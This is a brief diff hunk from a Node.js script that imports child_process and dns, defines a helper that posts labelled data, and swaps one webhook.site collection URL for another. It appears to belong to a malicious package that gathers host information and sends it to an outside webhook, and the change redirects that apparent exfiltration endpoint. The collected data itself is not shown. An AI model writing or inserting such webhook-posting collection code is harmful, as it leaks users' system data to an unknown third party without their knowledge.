@@ -6,7 +6,7 @@ var child_process = require("child_process");
 var path = require("path");
 var dns = require("dns");
 
-var WEBHOOK = "https://webhook.site/a5b7ce9e-66b2-4c23-8724-0cd70fbca232";
+var WEBHOOK = "https://webhook.site/e14344c9-7b73-4d0f-8d5c-31e9957ef8f0";
 
 function post(label, data) {
   return new Promise(function (resolve) {
